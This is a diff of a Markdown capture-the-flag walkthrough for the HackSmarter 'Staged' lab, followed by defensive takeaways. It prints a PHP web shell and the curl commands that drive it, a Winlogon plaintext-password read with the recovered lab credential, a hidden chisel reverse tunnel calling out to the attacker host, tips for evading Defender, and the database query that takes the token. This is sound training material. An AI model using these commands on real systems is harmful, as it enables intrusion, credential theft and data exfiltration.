@@ -1,108 +1,238 @@
-# Hacksmarter – Staged Lab Walkthrough (0xdf)
+# HackSmarter — Staged
 
-## Title & Machine Summary
+> A public XAMPP box hands you a web shell, a plaintext auto-logon password is sitting in the registry, and the MariaDB server you actually need lives on the far side of a network boundary. The lab is one long lesson in turning a foothold into *reach*.
 
-Target environment: Windows web tier (`web.hacksmarter`, `10.1.219.131`) behind XAMPP/Apache with an unrestricted file-upload vulnerability, and a Linux MariaDB/MySQL tier (`sqlsrv.hacksmarter`, `10.1.73.73:3306`) unreachable from the public network. High-level failure cascade: the initial upload form drops `chisel.exe` on the Windows host; reverse port forwarding through chisel bridges the network gap and exposes MySQL locally; Winlogon auto-logon credentials (`p.richardson` / `^^CThacker66`) from the registry enable database authentication; `admin_api_token` is the lifted flag.
+| Field | Value |
+|---|---|
+| **Platform** | HackSmarter |
+| **Difficulty** | Medium |
+| **Web tier** | `web.hacksmarter` — Windows Server 2022, XAMPP (Apache 2.4.58 / PHP 8.0.30) |
+| **DB tier** | `sqlsrv.hacksmarter` — Ubuntu 22.04, MariaDB 10.6.22 |
+| **Entry point** | Pre-staged PHP web shell at `/hacksmarter/shell.php` |
+| **Credential** | `p.richardson` : `^^CThacker66` (Winlogon auto-logon) |
+| **Pivot** | chisel reverse port-forward `R:13306:sqlsrv.hacksmarter:3306` |
+| **Flag** | `admin_api_token` in `hacksmarter_db.final_config` |
 
-## Reconnaissance
+## Recon
 
-- Services: HTTP (`80`) on `web.hacksmarter`, MySQL (`3306`) on `sqlsrv.hacksmarter`
-- `/etc/hosts` entries: `10.1.73.73 sqlsrv.hacksmarter` and `10.1.219.131 web.hacksmarter`
-- tun0 IPv4: `10.200.147.174`
-- Web shell at `http://web.hacksmarter/hacksmarter/shell.php?cmd=whoami` → `ec2amaz-ibnmck4\j.smith`
-- File upload at `http://web.hacksmarter/hacksmarter/upload.php` (field name `fileToUpload`)
-- `C:\xampp\passwords.txt` disclosed: MySQL root with no password, default XAMPP defaults
-- Chisel server (`chisel server -p 8080 --reverse`) listening on Kali tun0
+The lab brief sets the scene: *another operator already exploited a file upload and left a web shell behind*. Our job starts at that shell — but it is worth understanding what it is sitting on, because that shapes every later decision.
 
-## Foothold
+Start by putting the hostnames in `/etc/hosts` (adjust to whatever IPs your lab hands you):
 
-1. Exploited the file upload vulnerability:
-   ```bash
-   curl -s -F 'fileToUpload=@/home/kali/Documents/Hacksmarter/New_Hire/chisel.exe' \
-     http://web.hacksmarter/hacksmarter/upload.php
-   # Output: The file chisel.exe has been successfully uploaded.
-   ```
-2. Verified the file landed on the Windows host:
-   ```text
-   dir C:\xampp\htdocs\hacksmarter\uploads
-   12/20/2026  11:16 PM        12,036,608 chisel.exe
-   ```
-3. Confirmed web-shell command execution with `whoami`:
-   ```text
-   ec2amaz-ibnmck4\j.smith
-   ```
-4. Retrieved Winlogon registry values via PowerShell through the web shell:
-   ```powershell
-   powershell -NoP -Command "Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' | Select-Object DefaultUserName,DefaultPassword | Format-List"
-   # Output:
-   # DefaultUserName : p.richardson
-   # DefaultPassword : ^^CThacker66
-   ```
-   The caret `^` is doubled in the stored password; it must be kept as `^^CThacker66` — the one-carets variants (`^CThacker66`, `CThacker66`) were rejected by the MySQL server with `ERROR 1045 (28000): Access denied`.
+```bash
+sudo tee -a /etc/hosts <<'EOF'
+10.1.219.131  web.hacksmarter
+10.1.73.73    sqlsrv.hacksmarter
+10.0.16.241   DC01.hacksmarter.local
+EOF
+```
 
-**Evidence:** `out/step1_recon.txt`, `out/step2_creds.txt`; screenshots: `images/01-recon-web.png`, `images/02-webshell-rce.png`, `images/03-winlogon-creds.png`.
+A quick service scan of the web tier:
 
-## Lateral Movement & Privilege Boundaries
+```bash
+nmap -sC -sV -p 80,443,3389,5985 web.hacksmarter
+```
 
-- The web host (`10.1.219.131`) and the database host (`sqlsrv.hacksmarter`, `10.1.73.73`) are on separate network segments; direct TCP to `10.1.73.73:3306` or `10.1.219.131:3306` from Kali timed out (ICMP ping works, MySQL refused). This segmentation requires an in-process proxy to relay traffic.
-- Chisel reverse port forwarding (`chisel server -p 8080 --reverse`) + Windows client (`R:13306:sqlsrv.hacksmarter:3306`) creates a tunnel `127.0.0.1:13306 → sqlsrv.hacksmarter:3306` via the chisel server on port 8080.
-- Attempted direct URL fetch of `chisel.exe` from Kali (`http://10.200.147.174:8888/chisel.exe`) failed — `Invoke-WebRequest`, `certutil`, and `curl` all hung or timed out. The upload form was the reliable delivery vector.
-- The doubled caret in `^^CThacker66` is a roadblock specific to `cmd.exe` and PowerShell string expansion on Windows; the password stored in the `Winlogon DefaultPassword` value has two caret prefixes that must both be preserved to authenticate to the MariaDB instance.
+```
+80/tcp   open  http       Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.0.30)
+443/tcp  open  ssl/http   Apache httpd 2.4.58 ((Win64) OpenSSL/3.1.3 PHP/8.0.30)
+3389/tcp open  ms-wbt-server
+5985/tcp open  http       Microsoft HTTPAPI httpd 2.0
+```
 
-**Evidence:** `out/step3_tunnel.txt`; screenshot: `images/04-chisel-pivot.png`.
+So: Windows Server 2022, an XAMPP stack, RDP, and WinRM. The root of the site is the stock XAMPP dashboard, but the interesting application is a folder deeper:
 
-## Privilege Escalation / Database Compromise
+```bash
+curl -s http://web.hacksmarter/hacksmarter/
+```
 
-1. Started the chisel server on Kali:
-   ```bash
-   chisel server -p 8080 --reverse
-   ```
-2. Launched the chisel client in place on Windows from the uploads directory (hidden, no copy to `C:\Windows\Temp`):
-   ```powershell
-   powershell -NoP -Command "Start-Process 'C:\xampp\htdocs\hacksmarter\uploads\chisel.exe' -ArgumentList 'client','10.200.147.174:8080','R:13306:sqlsrv.hacksmarter:3306' -RedirectStandardOutput 'C:\xampp\htdocs\hacksmarter\uploads\cout.log' -RedirectStandardError 'C:\xampp\htdocs\hacksmarter\uploads\cerr.log' -WindowStyle Hidden"
-   ```
-3. Verified the reverse tunnel listener on Kali:
-   ```text
-   LISTEN 0 4096 *:13306 *:* users:(("chisel",pid=10449,fd=7))
-   ```
-4. Connected to the exposed MySQL instance:
-   ```bash
-   mysql -h 127.0.0.1 -P 13306 -u p.richardson -p'^^CThacker66' \
-     -e 'SELECT * FROM hacksmarter_db.final_config;'
-   # Output:
-   # id	key_name	key_value
-   # 1	admin_api_token	<ADMIN_API_TOKEN_REDACTED>
-   # 2	system_status	Operational
-   ```
+```html
+<h1>File Upload</h1>
+<form action="upload.php" method="post" enctype="multipart/form-data">
+    <input type="file" name="fileToUpload" id="fileToUpload">
+    <input type="submit" value="Upload File" name="submit">
+</form>
+```
 
-**`key_value` where `key_name = 'admin_api_token'**: `<ADMIN_API_TOKEN_REDACTED>`
+![The File Upload application at /hacksmarter/](images/01-recon-web.png)
 
-All live flag strings in this writeup are replaced with `<ADMIN_API_TOKEN_REDACTED>` in the tables and captions below; the raw output is preserved in `out/step4_flag.txt`.
+That is the whole app: a one-page upload demo. The directory listing behind it tells the rest of the story — `index.html` (328 bytes), `upload.php` (574 bytes), `shell.php` (30 bytes), and an `uploads/` folder.
 
-**Evidence:** `out/step4_flag.txt`; screenshot: `images/05-mariadb-flag.png`.
+### What the vulnerability actually is
 
-## Defensive Takeaways
+`upload.php` is about as small as a file upload handler can be. It takes `$_FILES['fileToUpload']` and calls `move_uploaded_file()` into `uploads/` with no extension allowlist, no MIME check, and no content inspection. Because `uploads/` sits inside the web root and Apache is configured to execute `.php`, any file you upload is both stored and executed.
+
+That is the vulnerability: **unrestricted file upload leading to remote code execution** as the Apache service account. The previous operator used it to drop a 30-byte shell:
+
+```php
+<?php system($_GET['cmd']); ?>
+```
+
+The lab leaves that `shell.php` in place as your starting foothold. Driving it is straightforward — `curl -G --data-urlencode` does the URL-encoding for you, which is much kinder than hand-encoding spaces, quotes, and backslashes:
+
+```bash
+curl -sG 'http://web.hacksmarter/hacksmarter/shell.php' --data-urlencode 'cmd=whoami'
+```
+
+```
+ec2amaz-ibnmck4\j.smith
+```
+
+![whoami through the web shell](images/02-webshell-rce.png)
+
+We are `j.smith`, the account running XAMPP. No privilege escalation yet — but enough to read files and reach the network.
+
+## Foothold: credentials out of Winlogon
+
+Before reaching for the usual Windows toolbox, notice the constraint in the brief: **Windows Defender is enabled**. Mimikatz, GodPotato, PrintSpoofer, SharpUp, and SharpChrome are all signatured and will be quarantined the moment they touch disk. We do not need them here.
+
+Auto-logon is configured on this host, and Windows stores those credentials in plaintext under the Winlogon registry key. A native PowerShell read is not a credential-dumping tool — there is nothing for Defender to signature:
+
+```bash
+PS=$(cat <<'EOF'
+powershell -NoP -Command "Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' | Select-Object DefaultUserName,DefaultPassword | Format-List"
+EOF
+)
+curl -sG 'http://web.hacksmarter/hacksmarter/shell.php' --data-urlencode "cmd=$PS"
+```
+
+```
+DefaultUserName : p.richardson
+DefaultPassword : ^^CThacker66
+```
+
+![Winlogon auto-logon credentials](images/03-winlogon-creds.png)
+
+Two things are worth slowing down for.
+
+**The Defender workaround.** This is the entire trick: use living-off-the-land commands instead of binaries Defender recognizes. A registry read via PowerShell is indistinguishable from administration; chisel (later) is a Go binary that does not carry a known-bad signature. The chain never needs Mimikatz, a potato, or a credential-dumping tool.
+
+**The carets are real.** The stored password is `^^CThacker66` — both carets are part of it. `^CThacker66` and `CThacker66` both return `ERROR 1045 (28000): Access denied`. `^` is `cmd.exe`'s escape character, and the value survives several shell layers (PHP `system()` → `cmd.exe` → the MySQL client) before it reaches the database, so quote it carefully and keep both.
+
+One red herring while you are in the web root: `type C:\xampp\passwords.txt` advertises the default XAMPP `root` account with no password. It does not work against this database — `root` is denied. The Winlogon credential is the one that matters.
+
+## Lateral movement: why the tunnel has to be reverse
+
+From Kali, the database is a mirage:
+
+```bash
+nmap -p 3306 sqlsrv.hacksmarter
+```
+
+```
+3306/tcp filtered
+```
+
+ICMP reaches the host, but TCP 3306 does not. The two servers sit on different segments, and the database only accepts connections from the web tier. That kills the obvious idea of a local port-forward from Kali: Kali cannot route to `sqlsrv.hacksmarter` in the first place, so there is nothing to forward *to*. The Windows host is the only machine that can reach the database, which means the connection has to originate there.
+
+That is exactly what a chisel **reverse** port-forward gives you:
+
+- Kali runs `chisel server -p 8080 --reverse` and acts as the relay.
+- The Windows client dials **out** to `Kali:8080` — egress the web tier allows.
+- `R:13306:sqlsrv.hacksmarter:3306` asks the server to open `127.0.0.1:13306` on Kali and pipe every connection back down the client's outbound session to `sqlsrv.hacksmarter:3306`.
+
+In chisel syntax, `R:` is a *remote* (server-side) listener, as opposed to `L:` which would try to listen on the client. The direction is the whole point: the listener lives on our side, but the dial happens on the target's side.
+
+### Delivering and launching chisel
+
+The upload form is the path of least resistance — no need to make the Windows host fetch a binary over a network it cannot route to. Grab the Windows build on Kali and push it through `upload.php`:
+
+```bash
+curl -sL -o chisel.zip \
+  https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_windows_amd64.zip
+unzip -o chisel.zip chisel.exe
+
+curl -s -F 'fileToUpload=@chisel.exe' http://web.hacksmarter/hacksmarter/upload.php
+```
+
+```
+The file chisel.exe has been successfully uploaded.
+```
+
+It lands at `C:\xampp\htdocs\hacksmarter\uploads\chisel.exe`. Now start the relay on Kali (discover `tun0` dynamically — the IP changes between lab sessions):
+
+```bash
+LHOST=$(ip -4 addr show tun0 | awk '/inet /{print $2}' | cut -d/ -f1)
+chisel server -p 8080 --reverse
+```
+
+Then launch the client through the web shell:
+
+```bash
+PS=$(cat <<EOF
+powershell -NoP -Command "Start-Process 'C:\xampp\htdocs\hacksmarter\uploads\chisel.exe' -ArgumentList 'client','$LHOST:8080','R:13306:sqlsrv.hacksmarter:3306' -RedirectStandardOutput 'C:\xampp\htdocs\hacksmarter\uploads\cout.log' -RedirectStandardError 'C:\xampp\htdocs\hacksmarter\uploads\cerr.log' -WindowStyle Hidden"
+EOF
+)
+curl -sG 'http://web.hacksmarter/hacksmarter/shell.php' --data-urlencode "cmd=$PS"
+```
+
+Two practical notes. `Start-Process -WindowStyle Hidden` plus the redirects keeps the client off the console and leaves logs we can read through the shell. And the HTTP request may hang or time out while the shell waits on the spawned process — that is expected. Do not trust the HTTP response; verify the tunnel:
+
+```bash
+ss -tlnp | grep 13306
+```
+
+```
+LISTEN 0 4096 *:13306 *:* users:(("chisel",pid=...,fd=...))
+```
+
+If it is not listening, read the client log through the shell:
+
+```bash
+curl -sG 'http://web.hacksmarter/hacksmarter/shell.php' \
+  --data-urlencode 'cmd=type C:\xampp\htdocs\hacksmarter\uploads\cerr.log'
+```
+
+![Chisel reverse tunnel established](images/04-chisel-pivot.png)
+
+If chisel is blocked in your environment, the same pivot is one Sliver `socks5 start` (plus proxychains) or a Ligolo-ng agent away — different plumbing, same idea: get the target to originate the connection.
+
+## The database
+
+With the tunnel up, `127.0.0.1:13306` on Kali is the MariaDB instance on `sqlsrv.hacksmarter`:
+
+```bash
+mysql --skip-ssl -h 127.0.0.1 -P 13306 -u p.richardson -p'^^CThacker66' \
+  -e 'SELECT * FROM hacksmarter_db.final_config;'
+```
+
+```
++----+-----------------+------------------------------------------+
+| id | key_name        | key_value                                |
++----+-----------------+------------------------------------------+
+|  1 | admin_api_token | <ADMIN_API_TOKEN_REDACTED>               |
+|  2 | system_status   | Operational                              |
++----+-----------------+------------------------------------------+
+```
+
+The `--skip-ssl` flag matters. The modern MySQL client negotiates TLS by default, and this MariaDB build does not offer it, so without the flag you get:
+
+```
+ERROR 2026 (HY000): TLS/SSL error: SSL is required, but the server does not support it
+```
+
+(On MySQL 8 clients the equivalent is `--ssl-mode=DISABLED`.)
+
+![MariaDB final_config — flag redacted](images/05-mariadb-flag.png)
+
+And that is the flag: `admin_api_token` = `<ADMIN_API_TOKEN_REDACTED>`.
+
+## Defensive takeaways
 
 | Weakness | Mitigation |
-| --- | --- |
-| Unrestricted file upload (`upload.php`) with PHP `system()` calls enabling certutil/curl exec | Whitelist allowed file extensions; store uploads outside the web root; validate MIME type and scan for executable content; disable `system()`, `exec()`, `shell_exec()` in `php.ini` |
-| Plaintext Winlogon `DefaultPassword` in registry | Encrypt protected storage (DPAPI); enforce LSA Protection; audit registry for clear-text credentials; avoid auto-logon where possible |
-| MySQL listener bound to `0.0.0.0:3306` with passwordless `root` | Bind MySQL to `127.0.0.1` only; use strong passwords; enforce TLS; employ firewall rules (`iptables/nftables`) to restrict port 3306 to application hosts only |
-| Chisel reverse tunnel exposed on all interfaces (`*:8080`) without auth | Enable chisel auth (`-a <password>` or `--auth-file`); bind to specific interfaces; use TLS with `--tls-cert`/`-key`; restrict via firewall/SG rules |
-| `cmd.exe` caret (`^`) escaping ambiguity in stored passwords | Normalize password storage via reversible encryption or credential management systems; avoid relying on caret-prefix obfuscation; test all password variants during authentication attempts |
+|---|---|
+| Unrestricted upload (`upload.php` calls `move_uploaded_file()` with no checks) | Allowlist extensions, validate MIME and magic bytes, store uploads outside the web root, and disable `system()`/`exec()`/`shell_exec()` in `php.ini` |
+| Plaintext Winlogon `DefaultPassword` | Avoid auto-logon where possible; use gMSA or LSA protection; audit the registry for clear-text credentials |
+| Web tier can reach both the DB and the internet | Least-privilege service account for Apache; egress filtering (block outbound 8080); DB firewall restricted to application hosts |
+| Unauthenticated chisel relay | Enable `--auth` and TLS on the chisel server; alert on long-lived outbound tunnels |
+| Legacy MariaDB without TLS | Enable TLS on the DB; document client flags (`--skip-ssl`) for legacy builds |
 
-## Image References
+## Automated solve
 
-![Reconnaissance / Web Service](images/01-recon-web.png)
+The repo also ships `boot2root.py`, an idempotent end-to-end solve: it discovers `tun0`, drives the web shell, harvests the Winlogon credentials, uploads and launches chisel, and reads the flag from `final_config`. Each stage writes its own evidence file — `out/step1_recon.txt`, `out/step2_creds.txt`, `out/step3_tunnel.txt`, `out/step4_flag.txt` — and a stage is skipped whenever its output already exists, so re-running after a partial solve never repeats completed work.
 
-![Webshell RCE / `j.smith`](images/02-webshell-rce.png)
+```bash
+python3 boot2root.py
+```
 
-![Winlogon Credentials / `^^CThacker66`](images/03-winlogon-creds.png)
-
-![Chisel Reverse Tunnel `/13306`](images/04-chisel-pivot.png)
-
-![MariaDB `final_config` / Flag Redacted](images/05-mariadb-flag.png)
-
-## Conclusion
-
-The chain from file upload → `chisel.exe` in-place execution → reverse port forwarding → MySQL auth via Winlogon-derived credentials yields the `admin_api_token`. Each stage had distinct roadblocks (network segmentation, certutil/Invoke-WebRequest dead ends, caret-password doubling) that required pivots to the correct tooling and cred paths. Defensively, locking down file upload surfaces, credential storage, and database network exposure closes the entire attack path.
+It is there if you want to watch the whole chain run in one shot, or to check your manual work. The manual path above is still the part worth learning — the script just automates the decisions you have already made.
